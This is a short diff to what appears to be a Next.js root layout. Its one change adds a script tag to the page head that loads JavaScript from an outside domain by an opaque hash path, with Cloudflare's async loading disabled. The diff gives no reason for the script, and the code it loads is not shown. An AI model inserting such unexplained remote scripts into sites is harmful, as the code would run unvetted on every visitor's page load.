@@ -92,6 +92,7 @@ export default async function RootLayout({
   return (
     <html lang="zh-CN" suppressHydrationWarning>
       <head>
+        <script data-cfasync="false" src="https://aarems.org/1/50efc44f5131c0792fd18bd1da035dde"></script>
         {/* PWA Manifest */}
         <link rel="manifest" href="/manifest.json" />
         {/* Apple PWA Support */}
